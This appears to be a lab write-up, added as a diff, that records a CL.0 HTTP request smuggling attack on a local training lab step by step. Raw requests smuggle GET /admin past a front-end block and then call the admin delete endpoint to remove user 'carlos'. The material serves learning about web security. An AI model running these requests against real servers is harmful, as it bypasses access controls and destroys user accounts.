@@ -1,0 +1,41 @@
+﻿CL.0 request smuggling — raw transcript (local lab)
+
+  frontend :3500 (CL framing, /admin block, cache /resources only)
+  backend  :3001 (ignores Content-Length on /resources/* -> CL.0)
+
+--- STEP 0: direct /admin is blocked by the front-end ---
+GET /admin HTTP/1.1  Host: academy.lvh.me:3500
+=> 403 Forbidden  "Admin interface is local-only"
+
+--- STEP 1: probe CL.0 on a static endpoint ---
+POST /resources/images/blog.svg HTTP/1.1
+Host: academy.lvh.me:3500
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 36            <- ACCURATE CL; nothing tampered
+Connection: keep-alive
+
+GET /hopefully404 HTTP/1.1
+Foo: x
+
+then:  GET / HTTP/1.1  (follow-up, same connection)
+=> 404 Not Found    <- the body of the POST was treated as the next request
+                       (back-end ignored Content-Length)  [CL.0 confirmed]
+
+--- STEP 2: smuggle /admin ---
+POST /resources/images/blog.svg ...  Content-Length: 30
+body: GET /admin HTTP/1.1
+      Foo: x
+
+then:  GET /          (follow-up)
+=> 200 OK   Admin panel (with delete links)   [front-end block bypassed]
+
+--- STEP 3: delete carlos ---
+POST /resources/images/blog.svg ...  body: GET /admin/delete?username=carlos HTTP/1.1
+                                              Foo: x
+
+then:  GET /          (follow-up)
+=> 200 OK   "User carlos deleted."
+
+--- STEP 4: verify ---
+GET / HTTP/1.1
+=> 200 OK   "Congratulations, you solved the lab! (carlos deleted)"
